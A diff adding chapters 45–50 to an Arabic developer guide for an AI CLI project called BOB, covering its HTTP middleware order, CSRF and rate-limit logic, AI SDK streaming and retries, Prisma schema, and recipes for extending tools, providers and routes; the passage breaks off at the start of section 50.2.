@@ -54,6 +54,24 @@
 42. [دليل الأدوات الميداني (Tool Field Guide)](#42-دليل-الأدوات-الميداني)
 43. [سجل القرارات والتغييرات المعمارية (Decision & Change Log)](#43-سجل-القرارات-والتغييرات-المعمارية)
 44. [خارطة التحقق الحية (Living Verification Map)](#44-خارطة-التحقق-الحية)
+45. [تشريح طبقة HTTP والمتحكمات سطراً بسطر](#45-تشريح-طبقة-http-والمتحكمات)
+46. [دليل AI SDK المتقدم](#46-دليل-ai-sdk-المتقدم)
+47. [قاعدة البيانات والمحادثات بعمق](#47-قاعدة-البيانات-والمحادثات-بعمق)
+48. [وصفات التطوير اليومي](#48-وصفات-التطوير-اليومي)
+49. [خريطة الملفات الذهنية](#49-خريطة-الملفات-الذهنية)
+50. [سيناريوهات نهاية-لنهاية موسعة](#50-سيناريوهات-نهاية-لنهاية-موسعة)
+51. [حراس الأمان الأربعة سطراً بسطر](#51-حراس-الأمان-الأربعة)
+52. [محرك CLI بالتفصيل](#52-محرك-cli-بالتفصيل)
+53. [الواجهة العميقة](#53-الواجهة-العميقة)
+54. [الإعدادات والسكربتات](#54-الإعدادات-والسكربتات)
+55. [الأداء والحدود والميزانيات](#55-الأداء-والحدود-والميزانيات)
+56. [دورة حياة الرموز والمصادقة بعمق](#56-دورة-حياة-الرموز-والمصادقة-بعمق)
+57. [أنماط التصميم في المشروع](#57-أنماط-التصميم-في-المشروع)
+58. [خريطة الأعراض↔الأسباب](#58-خريطة-الأعراض↔الأسباب)
+59. [سيناريوهات اختبار يدوي موسعة](#59-سيناريوهات-اختبار-يدوي-موسعة)
+60. [مرجع أوامر CLI الكامل](#60-مرجع-أوامر-cli-الكامل)
+61. [قاعدة البيانات ERD والمخطط](#61-قاعدة-البيانات-erd-والمخطط)
+62. [Middlewares — الطبقة كاملة](#62-middlewares--الطبقة-كاملة-بالترتيب)
 
 ---
 
@@ -6655,6 +6673,1865 @@ cd client && npx tsc --noEmit && npx eslint . && npm run build
 - الفصل 44 هو **خريطة تحقق** تبقى خضراء مع كل تغيير.
 
 هذه الفصول تكمّل الفصول 1–40: تلك تبني المشروع من الصفر، وهذه تشرح المشروع الحي كما هو.
+
+---
+
+
+---
+
+## 45. تشريح طبقة HTTP والمتحكمات سطراً بسطر (HTTP Layer Line-by-Line)
+
+هذا الفصل يقرأ `app.ts` والمتحكمات كما يقرأها المترجم: كل وسيط، كل سطر له سبب. القاعدة الذهبية: **الترتيب نفسه جزء من الأمان** — تحريك سطر واحد قد يفتح ثغرة.
+
+### 45.1 ترتيب الوسطاء في `app.ts` — ولماذا هذا الترتيب بالذات
+
+```
+app.disable("x-powered-by")          ← إخفاء بصمة التقنية
+app.use(securityHeaders)             ← 1. ترويسات أمان على كل استجابة
+app.use(cors(corsOptions()))         ← 2. CORS قبل المصادقة
+app.all("/api/auth/*splat", toNodeHandler(auth))  ← 3. Better Auth قبل JSON!
+app.use(express.json({ limit: "512kb" }))         ← 4. تحليل الجسم
+app.use(originGuard)                 ← 5. حماية CSRF للكتابة بالكوكيز
+app.use(globalRateLimit middleware)  ← 6. ميزانية عامة + ترويسات الحصة
+app.get("/health")                   ← 7. فحص صحة بلا قاعدة بيانات
+app.get("/device")                   ← 8. إعادة توجيه device flow
+app.use("/api", createApiRouter())   ← 9. مسارات الـ API
+app.use(notFoundHandler)             ← 10. 404
+app.use(errorHandler)                ← 11. معالج الأخطاء — آخر شيء دائماً
+```
+
+**لماذا كل موضع مهم:**
+
+- **securityHeaders أولاً**: يجب أن تُطبَّق حتى على استجابات الأخطاء والـ 404 — لو كانت متأخرة لما وصلت لرد 429.
+- **CORS قبل المصادقة**: استجابات الرفض (401/403) تحتاج ترويسات CORS صحيحة ليقرأها المتصفح — وإلا تظهر كخطأ شبكة غامض.
+- **Better Auth قبل `express.json()` — أخطر سطر في الملف**: `toNodeHandler` يحتاج قراءة جسم الطلب **الخام** (raw stream). `express.json()` يستهلك الـ stream، فلو تقدّم عليه تعطّل تسجيل الدخول وتبادل الرموز **بصمت** — بلا خطأ واضح. التعليق في الكود يقولها حرفياً.
+- **originGuard بعد JSON وقبل rate-limit**: لا فائدة من استهلاك حصة معدل لطلب سيُرفض أصلاً بـ 403.
+- **rate-limit عام قبل المسارات**: حتى طلبات 404 تستهلك حصة — وإلا كان 404 قناة مجانية لاستنزاف المعالج.
+- **errorHandler أخيراً**: يلتقط `next(error)` من كل ما سبقه؛ تقديمه يكسر الالتقاط.
+
+### 45.2 `securityHeaders` — كل ترويسة وحالتها
+
+| الترويسة | تحمي من | متى |
+| :--- | :--- | :--- |
+| `X-Content-Type-Options: nosniff` | MIME sniffing — تنفيذ ملف كسكربت | دائماً |
+| `X-Frame-Options: DENY` | clickjacking — تأطير الاستجابة | دائماً |
+| `Referrer-Policy: no-referrer` | تسريب URL للجهات الخارجية | دائماً |
+| `Cross-Origin-Opener-Policy: same-origin` | هجمات window.opener | دائماً |
+| `Cross-Origin-Resource-Policy: same-site` | تحميل الموارد cross-origin | دائماً |
+| `Permissions-Policy` | تعطيل geolocation/mic/camera غير المستخدمة | دائماً |
+| `Cache-Control: no-store` + `Pragma` | تخزين استجابات `/api/` في وسطاء | مسارات API فقط |
+| `Strict-Transport-Security` | downgrade لـ HTTP | **production فقط** — على HTTP محلي يكون خطراً |
+
+### 45.3 `originGuard` — منطق CSRF في 60 سطراً
+
+الدالة تقرر بثلاث حالات خروج مبكر قبل المقارنة الحاسمة:
+
+```
+1. SAFE_METHODS (GET/HEAD/OPTIONS)     → next()   // لا تغيير حالة = لا CSRF
+2. Authorization: Bearer ...           → next()   // المتصفح لا يضيفها تلقائياً
+3. لا Origin ولا Referer               → next()   // curl/عملاء أصليون غير متصفحات
+4. origin ∈ env.trustedOrigins         → next()
+5. غير ذلك                              → 403 ApiError
+```
+
+**لماذا Bearer يمر دائماً؟** هجمات CSRF تعتمد على أن المتصفح يرفق الكوكي **تلقائياً**. `Authorization` ترويسة لا يضيفها المتصفح لطلب أجنبي — فلا يمكن لموقع خبيث سرقة جلسة CLI. هذا هو السبب المعماري لفصل نمطي المصادقة.
+
+**`resolveOrigin` دقيق ب purposes:**
+- `URL.origin` يوحّد الصيغة — `https://app.com:443` و`https://app.com` يتطابقان.
+- Origin مشوّه يُعاد **خاماً** ليُرفض في المقارنة (fail-closed).
+- Referer مشوّه يُعاد `null` → يعامل كأنه بلا أصل → يمر (fail-open للقراءة فقط? لا — هو POST بلا أصل = عميل غير متصفح).
+
+### 45.4 `requireAuth` — الفصل المقصود بين resolve و require
+
+```typescript
+resolveAuthContext(req)  → AuthContext | null   // لا يرمي — حالة "لا جلسة" متوقعة
+requireAuth               → يرفق req.auth أو 401 // للمسارات المحمية
+getAuthContext(req)       → AuthContext          // للـ controllers — يرمي 401
+```
+
+- `auth.api.getSession({ headers: fromNodeHeaders(req.headers) })` — Better Auth يقرأ كوكي **أو** Bearer من نفس الترويسات، لذا مسارا الويب والـ CLI يمران بنفس الكود.
+- `catch → null` وليس 500: رمز منتهي/مشوّه = 401 عادية، تُسجَّل debug فقط.
+- `?? undefined` يميّز "لم تُجرَ مصادقة" عن "جلسة فارغة" في النوع.
+- `getAuthContext` يرمي بدل إعادة undefined → TypeScript يضيّق النوع في كل controller بلا فحوص null مكررة.
+
+### 45.5 `conversation.controller.ts` — قالب كل معالج
+
+كل معالج يتبع نفس الطابور الأربعة:
+
+```typescript
+export const X = asyncHandler(async (req, res) => {
+  const { user } = getAuthContext(req);              // 1. هوية من الجلسة فقط
+  const input = parseBody/parseParams/parseQuery(schema, ...); // 2. تحقق zod
+  const result = await conversationService.X(...);   // 3. قواعد العمل
+  if (!result) throw ApiError.notFound(...);         // 4. 404 لا 403
+  res.status(...).json({ conversation: toWireX(result) }); // 5. wire format
+});
+```
+
+**تفاصيل دقيقة تستحق الحفظ:**
+
+- `getConversation`: `user.id` يُمرَّر للاستعلام نفسه — محادثة غير مملوكة تعيد `null` → 404. **404 وليس 403**: لا نكشف وجود المحادثة لمستخدم آخر (IDOR privacy).
+- `addMessage`: يفحص الملكية **قبل** الإضافة — وإلا كان كافياً معرفة `id` للمحادثة للكتابة فيها.
+- `autoTitle: true` — الخدمة تتحقق بنفسها أن هذه أول رسالة قبل اشتقاق العنوان، فلا يحتاج الـ controller فحصاً.
+- `toWireMessage` يسطّح `content` عبر `contentToText` — التخزين قد يكون JSON (أجزاء أدوات) لكن العملاء يتوقعون `string`.
+- `renameConversation`: سباق نادر بين التحديث وإعادة القراءة → fallback بشكل أدنى `{ id, title, mode: "", ... }` بدل null يربك العميل.
+
+### 45.6 `validators.ts` — الحدود التي تحمي Prisma
+
+| المخطط | ما يمنعه |
+| :--- | :--- |
+| `idParamSchema` | regex `^[A-Za-z0-9_-]{1,64}$` — لا `/` ولا `.` → لا path injection عبر id |
+| `createConversationSchema` | `mode` من enum فقط، `title` ≤200 حرف بعد trim |
+| `messageContentSchema` | نص ≤100K حرف أو record أو array ≤200 عنصر |
+| `listConversationsQuerySchema` | `limit` coerce → int 1..100 (افتراضي 50) |
+| `deviceRedirectQuerySchema` | `user_code` بصيغة `^[A-Z0-9-]{4,32}$` — يمنع open redirect/حقن معاملات في رابط `/device` |
+
+**أنواع مشتقة**: `z.infer<>` يجعل توقيعات المتحكمات تتبع المخططات تلقائياً — تعديل قاعدة = تحديث الأنواع بلا نسخ يدوي.
+
+### 45.7 `rate-limit.ts` — FixedWindowRateLimiter
+
+- خريطة `Map<"bucket:key", {count, resetAtMs}>` في الذاكرة — **نسخة واحدة فقط**؛ التوسع الأفقي يتطلب Redis/Postgres (موثق في رأس الملف).
+- `sweepExpired` كسول: مسح كامل كل 60 ثانية بدل مؤقّت حيّ (مؤقّت كان سيمنع `process.exit` النظيف).
+- العدّاد يزيد حتى للطلبات **المرفوضة** — فيبقى `remaining=0` والمحاولات محجوبة حتى نهاية النافذة (يمنع spam يعيد تعيين العدّاد).
+- `rateLimitKey`: `user.id` أولاً (أدق من IP خلف NAT)، ثم `req.ip`، ثم `"anonymous"`.
+- `applyRateLimitHeaders`: `RateLimit-Limit/Remaining/Reset` — العميل يعرف موقعه من الحصة **قبل** الحظر.
+
+---
+
+## 46. دليل AI SDK المتقدم (AI SDK Patterns in BOB)
+
+كيف يستخدم المشروع Vercel AI SDK v7 — الأنماط التي يجب فهمها قبل أي تعديل على `ai-service.ts` أو `model.factory.ts`.
+
+### 46.1 الفرق الجوهري: `streamText` مقابل `generateObject`
+
+| | `streamText` (Plan/محادثة) | `generateObject` (Agent) |
+| :--- | :--- | :--- |
+| الإخراج | نص متدفق + tool calls متعددة الخطوات | كائن واحد مطابق لـ Zod schema |
+| الحلقة | `stopWhen: isStepCount(20)` — حتى 20 خطوة | خطوة منطقية واحدة (مع retries داخلية) |
+| الأخطاء | `onError` callback + `textStream` accumulation | `NoObjectGeneratedError` عند فشل المطابقة |
+| الموقع | `performStream()` | `generateStructured()` |
+
+### 46.2 إعدادات `streamText` ولمعناها
+
+```typescript
+streamText({
+  model,                    // LanguageModel من model.factory
+  system: request.system,   // موجّه النظام — منفصل عن messages (v5+)
+  messages: request.messages, // ModelMessage[] — التاريخ فقط
+  tools: request.tools,     // ToolSet — undefined إن لم تُفعّل أدوات
+  temperature: request.temperature ?? (hasTools ? 0.3 : 0.5),
+  maxOutputTokens: 32_768,  // سقف سخي لنماذج "التفكير"
+  maxRetries: 3,            // تراجع أسّي داخل SDK للأخطاء العابرة
+  stopWhen: isStepCount(20),// بديل maxSteps في v5+
+  abortSignal,              // إلغاء المستخدم
+  onError: ({ error }) => { streamError = error; },
+})
+```
+
+**قرارات:**
+
+- **`system` منفصل عن `messages`**: في v5+/v7 إرسال `system` داخل messages مرفوض — `instructions` كان الخيار القديم.
+- **الحرارة المزدوجة**: 0.3 مع أدوات (استدعاءات حتمية)، 0.5 بدون (مرونة صياغة). القيمة الصريحة في `request.temperature` تتفوّق.
+- **`isStepCount` وليس رقم**: `stopWhen` يتوقع شرطاً، والرقم الخام لا يُفهم.
+- **`onError` يلتقط ولا يرمي**: خطأ التدفق قد يصل بعد نهاية `textStream` — لذلك `streamError` يُفحص **بعد** تجميع كل الخطوات وقبل الإرجاع.
+
+### 46.3 حلقة الأدوات: كيف تُنفَّذ
+
+```
+step.toolCalls[]   → ملخصات { toolName, toolCallId, input } → onToolCall (عرض فوري)
+step.toolResults[] → { toolName, toolCallId, output }
+```
+
+- الأدوات تُبنى من `getEnabledTools()` → `toolCatalog` → `selectFactory(entry, provider)`.
+- `preferBuiltInGrounding` (env `BOB_PREFER_GROUNDING=true`) + provider=google → نسخة Gemini المدمجة؛ وإلا المحلي (يعمل مع Ollama).
+- كل أداة `execute` قد ترمي أو تعيد `{ error }` — الـ SDK يمرر النتيجة للنموذج الذي يقرر الخطوة التالية.
+- `terminal` داخل `execute` يطلب `confirm` — أي أن "موافقة المستخدم" تحدث **داخل** دورة الـ SDK لا خارجها.
+
+### 46.4 `generateStructured` — ثلاثة مسارات فشل
+
+```
+generateObject({ model, schema, prompt, maxRetries: 3 })
+  ├─ نجاح → return object
+  ├─ isQuotaError (429) → رسالة "BOB setup" قابلة للتنفيذ
+  ├─ isOverloadedError (503) → retryWithFallbackModel()
+  │     └─ ensureFallbackModel() يبني النموذج البديل مرة واحدة ويخزّنه
+  └─ isSchemaMismatchError → إعادة واحدة بـ strictPrompt
+        "Reply with ONLY one JSON object… no markdown, no code fences"
+```
+
+**`isSchemaMismatchError` يكشف بالاسم والرسالة معاً:**
+
+```typescript
+name === "NoObjectGeneratedError" ||
+/did not match schema|No object generated/i.test(message)
+```
+
+- كشف بالاسم أولاً (دقيق عبر الإصدارات)، والرسالة كـ fallback للمزوّدين الذين يلفّون الخطأ.
+- الإعادة **لا تُضعف التحقق**: نفس `schema`، فقط prompt أوضح. `generateObject` يظل يفرض Zod.
+- فشل الإعادة → خطأ مغلّف `Structured generation failed: …` — بلا تسريب مكدّس للمستخدم.
+
+### 46.5 `stream()` — حارس `emittedOutput`
+
+```typescript
+let emittedOutput = false;
+const guarded = { ...request,
+  onTextChunk: (c) => { emittedOutput = true; request.onTextChunk?.(c); },
+  onToolCall:  (c) => { emittedOutput = true; request.onToolCall?.(c);  },
+};
+```
+
+- **القاعدة**: لا إعادة على fallback بعد خروج أي أثر للمستخدم — نص مطبوع أو أداة نُفّذت (قد تكون أمر طرفية!). التكرار = كوارث.
+- `onStatus` يخطر المستخدم عند التبديل: "🔁 model is overloaded — retrying…" — يمنع وهم التجميد.
+
+### 46.6 `model.factory.ts` — كيف يُبنى النموذج
+
+- `createModelFromUserConfig()` يقرأ `~/.better-auth/config.json` (المزوّد + المفتاح + النموذج).
+- `ResolvedAIConfig` يحمل `provider`, `model`, `fallbackModel`, ومفاتيح API.
+- `createModel({ ...config, model: fallbackId })` — البديل نفس المزوّد بنموذج مختلف (لا يخلط مفاتيح).
+- `ensureFallbackModel` lazy: يُبنى عند أول 503 فقط ويُخزَّن للجلسة — لا تكلفة تحميل动态 في كل طلب.
+
+### 46.7 سجل الأخطاء: من/provider → رسالة مستخدم
+
+| الخطأ الخام | الكاشف | ما يراه المستخدم |
+| :--- | :--- | :--- |
+| 429 quota | `isQuotaError` | "Run 'BOB setup'…" |
+| 503 high demand | `isOverloadedError` | retry صامت ثم رسالة 503 واضحة |
+| schema mismatch | `isSchemaMismatchError` | "↻ retrying…" ثم نجاح أو خطأ واضح |
+| غير ذلك | — | `AI request failed: …` / `Structured generation failed: …` |
+
+القاعدة: **السبب الأصلي في `cause`** — `new Error(msg, { cause })` يحفظ التتبع للتصحيح بينما الرسالة تبقى مقروءة.
+
+---
+
+## 47. قاعدة البيانات والمحادثات بعمق (Database & Conversations Deep Dive)
+
+### 47.1 `schema.prisma` — كل نموذج ودوره
+
+| النموذج | الدور | ملاحظات حرجة |
+| :--- | :--- | :--- |
+| `User` | الحساب | `@@unique([email])`؛ علاقات Cascade للحذف |
+| `Session` | جلسة دخول | `@@unique([token])`؛ `@@index([userId])`؛ ipAddress/userAgent للتدقيق |
+| `Account` | OAuth/محلي | `accessToken`/`refreshToken`/`idToken` من المزوّد |
+| `Verification` | رموز تحقق مؤقتة | `@@index([identifier])` |
+| `DeviceCode` | device flow | `deviceCode`+`userCode` فريدان؛ `status`/`pollingInterval`/`lastPolledAt` للتحكم في polling |
+| `Conversation` | محادثة | `mode` افتراضي `"chat"` **في المخطط** — لكن `validators.ts` يفرض `plan`/`agent` على الإنشاء عبر API؛ `title` nullable |
+| `Message` | رسالة | `role` نص حر (user/assistant/system/tool)؛ `content` String — نص أو JSON مسطّح؛ `@@index([conversationId])` |
+
+**مفارقة تستحق الفهم:** `schema.prisma` يقول `mode @default("chat")` بينما `validators.ts` يقول `default("plan")`. التطبيق الجديد يمر دائماً عبر الـ API (plan/agent فقط)، بينما القيمة الافتراضية في القاعدة تحمي الكتابات المباشرة النادرة (如 seeds/اختبارات). سجلات `chat` القديمة تُقرأ طبيعياً — الـ enum في zod يفحص **الإنشاء** فقط.
+
+### 47.2 `content` — لماذا String وليس Json
+
+`Message.content` نوعه `String` في Prisma لكن يخزّن:
+- نصاً عادياً لرسائل user/assistant النصية.
+- **JSON نصياً** لأجزاء الأدوات (tool calls/results) أو محتوى مركّب.
+
+`contentToText()` في `message-content.ts` يحوّل الشكلين إلى نص معروض. هذا الاختيار يجنب ترحيل Json column مع بقاء القدرة على تخزين أجزاء AI SDK.
+
+### 47.3 مسار المحادثة عبر الطبقات
+
+```
+CLI: chatService.addMessage(conversationId, role, content)
+  └─ apiRequest → POST /api/conversations/:id/messages { role, content }
+       └─ requireAuth → req.auth.user.id
+       └─ parseParams(idParamSchema) → id آمن
+       └─ parseBody(addMessageSchema) → role ∈ MESSAGE_ROLES, content محدود
+       └─ getWithMessages(id, user.id) → null → 404 (IDOR-safe)
+       └─ addMessage(conversation.id, role, content, { autoTitle: true })
+            └─ repository → prisma.message.create
+            └─ autoTitle: إن كانت أول رسالة user → اشتقاق title + rename
+```
+
+### 47.4 `conversation.service.ts` — قواعد العمل
+
+- `list(userId, limit)` — الأحدث أولاً، مع آخر رسالة كمعاينة فقط (لا كل الرسائل — أداء).
+- `create(userId, mode, title)` — الافتراضي `"plan"` على مستوى الخدمة أيضاً.
+- `getWithMessages(id, userId)` — محادثة + رسائلها، **مقيّدة بالملكية**.
+- `addMessage(..., { autoTitle })` — يتحقق "هل هذه أول رسالة user؟" قبل اشتقاق العنوان من أول ~60 حرفاً.
+- `delete`/`renameOwned` — `deleteMany`/`updateMany` **مقيّدة بـ userId** — يعيدان boolean بدل رمي خطأ، فالـ controller يقرر 404.
+
+### 47.5 `session.repository.ts` — جلسات Better Auth
+
+- تخدم `auth.api.getSession` عبر Prisma adapter — Better Auth يدير CRUD بنفسه؛ المستودع يغطي الاستعلامات المخصصة (مثل إحصاءات أو تنظيف).
+- `ipAddress`/`userAgent` يُخزَّنان عند الإنشاء — للتدقيق فقط، لا يُستخدمان في منطق.
+
+### 47.6 `chat.service.ts` (CLI-side) — العميل HTTP
+
+- ليس Prisma — **عميل HTTP** فوق `apiRequest` من `cli/lib/api-client.ts`.
+-Wire types خاصة (`ApiMessage`/`ApiConversation`) تعكس استجابة الخادم حرفياً بما فيها `title: string | null`.
+- `CliConversation` في `chat/types.ts` هو الشكل بعد `openConversation` (عنوان مضمون "Untitled" + محتوى مسطّح).
+
+### 47.7 auto-title — كيف يُشتق العنوان
+
+```
+أول رسالة user → service.addMessage(autoTitle: true)
+  └─ يتأكد: لا رسائل user سابقة في المحادثة
+  └─ title = أول ~60 حرفاً من contentToText(content)
+  └─ تحديث Conversation.title (PATCH داخلي أو update مباشر)
+```
+
+- العنوان `null` حتى أول رسالة —لذلك `ConversationSummary.title` في `client/lib/api.ts` نوعه `string | null`.
+- `renameConversation` (PATCH) للعميل الذي يريد عنواناً مخصصاً.
+
+### 47.8 ترحيلات Prisma
+
+```
+server/prisma/migrations/
+  ├─ 20260911031447_init/          ← الجداول الأساسية
+  └─ 20260911071218_better_auth/   ← جداول Better Auth (account/session/verification/deviceCode)
+```
+
+- `migration_lock.toml` يثبّت `postgresql` كـ provider.
+- `prisma.config.ts` في الجذر — Prisma 7 يحتاجه لتحديد schema + adapter.
+- `@prisma/adapter-pg` — Prisma 7 يعمل عبر adapter وليس datasource url مباشر.
+
+---
+
+## 48. وصفات التطوير اليومي (Daily Development Recipes)
+
+خطوات عملية لكل نوع تعديل شائع — "لو عايز تضيف X، اتبع Y".
+
+### 48.1 إضافة أداة جديدة (Tool)
+
+**مثال: أداة `git_status`**
+
+1. **المصنع** في `power-tools.ts` أو `local-tools.ts`:
+   ```typescript
+   export function createGitStatusTool(cwd = process.cwd()) {
+     return tool({
+       description: "Show git status of the working project.",
+       inputSchema: z.object({}),
+       execute: async () => { /* ... */ },
+     });
+   }
+   ```
+2. **سجّلها** في `toolCatalog` (`tool-registry.ts`):
+   ```typescript
+   { id: "git_status", name: "Git Status",
+     description: "...", local: () => createGitStatusTool(), enabled: false }
+   ```
+3. **استوردها** في رأس `tool-registry.ts`.
+4. **اختبر**: `npm run typecheck` → `BOB up` → يجب أن تظهر في المنتقي تلقائياً.
+
+**لا تحتاج تعديل**: `tool-selector.ts` (يقرأ الكتالوج)، `system-prompts.ts` (يصف الأدوات المفعّلة ديناميكياً)، `chat-with-plan.ts` (يستخدم `getEnabledTools()`).
+
+**بوابات إلزامية لأي أداة تمس النظام:**
+- مسارات ملفات → `resolveJailedPath` (قراءة) أو `resolveWritablePath` (كتابة).
+- أوامر → `analyzeShellCommand` + `approveCommand` + `buildChildEnv`.
+- شبكة → `fetchGuardedUrl` (SSRF).
+- مخرجات → `sanitizeTerminalOutput` + `truncate`.
+
+### 48.2 إضافة مزوّد AI جديد
+
+1. **`model.factory.ts`**: أضف case في `createModel`/`createModelFromUserConfig` — استورد مزوّد AI SDK (`@ai-sdk/xxx`) وابنِ `LanguageModel` من المفتاح.
+2. **`user-config.ts`**: أضف المزوّد لقائمة `provider` المسموحة + حقول الإعداد.
+3. **`setup.ts`**: أضف خياراً في معالج الإعداد التفاعلي.
+4. **`doctor.ts`**: أضف فحص اتصال للمزوّد الجديد.
+5. **`tool-registry.ts`**: `selectFactory` يقرر النسخة المدمجة — إن كان للمزوّد الجديد grounding مدمج، أضف حقل `google`-نظير (أو عمّم الاسم).
+
+### 48.3 إضافة أمر CLI جديد
+
+1. **`cli/commands/<group>/<name>.ts`**: صدّر دالة async — استخدم `intro/outro/text/confirm` من `@clack/prompts`.
+2. **`cli/main.ts`**: سجّل الأمر في Commander (`program.command(...)`).
+3. **المصادقة**: استدعِ `requireAuthenticatedUser()` إن كان الأمر يحتاج جلسة.
+4. **الـ API**: إن احتاج بيانات → `apiRequest` من `cli/lib/api-client.ts` — **لا Prisma**.
+
+### 48.4 إضافة مسار API جديد
+
+1. **`validators.ts`**: زود schema للمدخلات → استنتج الأنواع بـ `z.infer`.
+2. **`repositories/`**: استعلام Prisma خام — مقيّد بـ `userId` دائماً.
+3. **`services/`**: قواعد العمل + تحويل لكيانات العرض.
+4. **`controllers/`**: `asyncHandler` + `getAuthContext` + `parseBody/Params/Query` + `toWireX`.
+5. **`routes/`**: سجّل المسار في الراوتر الصحيح.
+6. **التحقق**: `curl -H "Authorization: Bearer $TOKEN" localhost:3005/api/...`.
+
+### 48.5 إضافة صفحة عميل جديدة
+
+1. **`client/app/<path>/page.tsx`**: page component (Server Component افتراضياً).
+2. **`client/lib/api.ts`**: أضف نوع wire + دالة `apiRequest` إن لزم.
+3. **الحماية**: صفحة محمية → تحقق `authClient.getSession()` في بداية الـ component أو middleware.
+4. **الأنماط**: استخدم مكونات `ui/` الجاهزة + `cn()` من `lib/utils` الحزمة.
+
+### 48.6 إضافة وضع محادثة ثالث (مستقبلاً)
+
+1. **`validators.ts`**: أضف القيمة لـ `CONVERSATION_MODES`.
+2. **`chat/`**: ملف `chat-with-<mode>.ts` جديد — اتبع بنية `chat-with-plan.ts` (حلقة + `recordUserTurn` + `runAssistantTurn`).
+3. **`wakeUp.ts`**: أضف خياراً في `select` + case في حلقة التبديل.
+4. **`system-prompts.ts`**: أضف `build<Mode>SystemPrompt`.
+5. **`client/lib/conversations.ts`**: أضف `MODE_META` للقيمة الجديدة.
+6. **`chat/types.ts`**: حدّث union الأنماط.
+
+### 48.7 تغيير نموذج افتراضي
+
+- `model.factory.ts` → `ResolvedAIConfig` الافتراضيات + `fallbackModel`.
+- `setup.ts` → القيم المعروضة في المعالج.
+- **لا تنسَ**: `fallbackModel` يجب أن يكون **نفس المزوّد** بنموذج مختلف — لا يبدّل المفاتيح.
+
+### 48.8 قاعدة ذهبية قبل أي commit
+
+```bash
+cd server && npm run typecheck && npm run build
+cd ../client && npx tsc --noEmit && npx eslint .
+```
+
+- أي فشل typecheck = لا commit.
+- `npm run build` في server يولّد `dist/` — الـ CLIWorldwide المثبّت globally عبر symlink يقرأ `src/` مباشرة (tsx)، لكن نشر npm يحتاج `dist/` حديثاً.
+
+---
+
+## 49. خريطة الملفات الذهنية (Mental File Map)
+
+لو نسيت بنية المشروع، هذه هي "الخريطة الذهنية" — 5 أسئلة تحدد موقع أي كود:
+
+| السؤال | الجواب | ابدأ من |
+| :--- | :--- | :--- |
+| "من يستقبل HTTP؟" | `app.ts` → `routes/` → `controllers/` | `server/src/app.ts` |
+| "من يتحقق من المدخلات؟" | `lib/validators.ts` (zod) | `server/src/lib/validators.ts` |
+| "من يملك قواعد العمل؟" | `services/` | `conversation.service.ts` |
+| "من يلمس القاعدة؟" | `repositories/` → Prisma | `conversation.repository.ts` |
+| "من ينفّذ الأدوات على جهازي؟" | `config/power-tools.ts` + `local-tools.ts` | `power-tools.ts` |
+| "من يبني أدوات AI SDK؟" | `cli/tools/tool-registry.ts` | `tool-registry.ts` |
+| "من يبني النموذج؟" | `cli/ai/model.factory.ts` | `model.factory.ts` |
+| "من يغلّف AI SDK؟" | `cli/ai/ai-service.ts` | `ai-service.ts` |
+| "من يبني موجّهات؟" | `cli/chat/system-prompts.ts` | `system-prompts.ts` |
+| "من يختار الوضع/الأدوات؟" | `cli/commands/ai/wakeUp.ts` | `wakeUp.ts` |
+| "من يصادق؟" | `lib/auth.ts` + `http/middleware/require-auth.ts` | `require-auth.ts` |
+| "من يحمي المسارات/الأوامر/الشبكة؟" | `lib/safe-path.ts`, `shell-command-guard.ts`, `ssrf-guard.ts` | `safe-path.ts` |
+| "من يعرض في الويب؟" | `client/app/` + `client/components/` | `client/app/page.tsx` |
+| "من يخزن المحادثات للعرض؟" | `client/lib/conversations.ts` + `api.ts` | `conversations.ts` |
+
+### 49.1 قاعدة "أين أبحث عن X"
+
+- **bug في رد AI**: `ai-service.ts` (stream/generateStructured) → `model.factory.ts` (النموذج) → `system-prompts.ts` (الموجّه).
+- **bug في أداة**: `power-tools.ts`/`local-tools.ts` (التنفيذ) → `tool-registry.ts` (التسجيل) → `tool-selector.ts` (العرض).
+- **bug في محادثة**: `conversation.controller.ts` → `conversation.service.ts` → `conversation.repository.ts` → `schema.prisma`.
+- **bug في مصادقة**: `lib/auth.ts` (Better Auth) → `require-auth.ts` (context) → `origin-guard.ts` (CSRF) → `cli/lib/api-client.ts` (العميل).
+- **bug في عرض**: `client/app/<page>` → `client/components/` → `client/lib/api.ts` → `client/lib/conversations.ts`.
+
+### 49.2 "لماذا صُمم هكذا؟" — أسئلة تصميم متكررة
+
+**س: ليه `ai-service.ts` مش في `config/`؟**
+ج: لأنه يخدم الـ CLI فقط (streamText/generateObject) — `config/` فيه أدوات وملفات، `ai/` فيه منطق النموذج.
+
+**س: ليه `chat.service.ts` في `services/` وهو عميل HTTP مش خدمة؟**
+ج: لأنه "خدمة" من منظور CLI (واجهة موحدة للمحادثات) — التنفيذ HTTP مجرد تفصيلة داخلية.
+
+**س: ليه `tool.config.ts` اتمسح؟**
+ج: كان façade يعيد تصدير `tool-registry.ts` — بعد توحيد الوصول لم يعد له مستورد واحد؛ الإبقاء عليه يعني صيانة واجهتين.
+
+**س: ليه Agent Mode مش بيستخدم tools؟**
+ج: توليد تطبيق كامل = قرار هيكلي واحد كبير (مجلد + ملفات + أوامر) — أنسب لـ `generateObject` بمخطط Zod من حلقة أدوات متعددة الخطوات التي قد تنتج تطبيقاً "ناقصاً".
+
+**س: ليه `edit_file` مش `write_file`؟**
+ج: `write_file` = overwrite كامل (مكلف + خطر على الأجزاء غير المقصودة). `edit_file` = استبدال مقتطف مطابق — preserves untouched code.
+
+---
+
+## 50. سيناريوهات نهاية-لنهاية موسعة (Extended E2E Scenarios)
+
+خمسة سيناريوهات كاملة تغطي كل أنماط الاستخدام — كل خطوة بما فيها ما يراه المستخدم وما يحدث في الخلفية.
+
+### 50.1 سيناريو: "عدّل bug في مشروعي"
+
+```
+المستخدم: cd my-project && BOB up
+  → selectTools: read_file + edit_file + list_files + terminal
+  → select: Plan Mode
+  → "There's a bug in src/auth.ts line 42"
+
+الخلفية:
+  1. recordUserTurn → POST /api/conversations/:id/messages
+  2. system prompt: cwd=my-project, tools=[read_file,edit_file,...]
+  3. streamText → النموذج يطلب list_files(".")
+     → الأداة تسرد → النموذج يطلب read_file("src/auth.ts")
+     → الأداة تقرأ → النموذج يحلل → يطلب edit_file(path, old_string, new_string)
+     → الأداة تستبدل → النموذج يطلب terminal("npm test")
+     → analyzeShellCommand → approveCommand → confirm("Allow?")
+     → المستخدم يوافق → exec → النتيجة → النموذج يلخص
+  4. addMessage("assistant", "Fixed…") → حفظ
+```
+
+**ما يجب أن يحدث**: كل استدعاء أداة يظهر "Using tool: X"، `terminal` يطلب موافقة، التعديل يظهر على القرص فوراً.
+
+### 50.2 سيناريو: "ابنِ API جديد من الصفر"
+
+```
